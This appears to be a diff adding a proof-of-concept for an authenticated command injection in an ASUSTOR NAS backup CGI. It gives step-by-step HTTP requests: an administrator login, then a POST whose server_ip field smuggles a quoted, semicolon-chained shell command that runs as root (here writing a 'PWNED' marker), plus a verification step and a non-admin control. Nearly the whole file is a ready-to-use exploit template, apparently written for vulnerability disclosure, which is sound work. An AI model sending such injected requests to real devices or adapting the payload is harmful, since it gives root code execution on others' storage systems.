@@ -1,0 +1,37 @@
+[Step 1] Log in as an ADM administrator account. The response contains the
+session id ("sid") and "isadministrators": true.
+
+POST /portal/apis/login.cgi HTTP/1.1
+Host: <target>:8000
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 51
+Connection: close
+
+act=login&account=admin&password=Admin123%21&stay=1
+
+[Step 2] Send the rsync client request with the session id in the query string
+and the injected payload in server_ip. The double quote (%22) closes the
+quoted rsync URL and the semicolon (%3B) starts the injected echo command; the
+CGI executes it as root. rsync itself then fails to connect, which does not
+matter because the shell has already run the injected command.
+
+POST /portal/apis/backupRestore/rsyncclient.cgi?sid=<sid from Step 1> HTTP/1.1
+Host: <target>:8000
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 166
+Connection: close
+
+act=get_module_folders&server_ip=192.0.2.10%22%3Becho%20PWNED%3E%2Ftmp%2Fasustor_rsync_poc%3B%22&server_port=873&rsync_user=u&rsync_passwd=p&module_path=m&task_name=t
+
+[Step 3] On the NAS, check the marker created by the root CGI process:
+
+  cat /tmp/asustor_rsync_poc
+  PWNED
+
+The HTTP response may be empty or contain an rsync connection error; the
+injected command has already executed at that point.
+
+[Control] Repeat Step 2 with a non-administrator session id. The handler
+rejects the request and the marker is not created:
+
+  { "success": false, "error_code": 5000 }
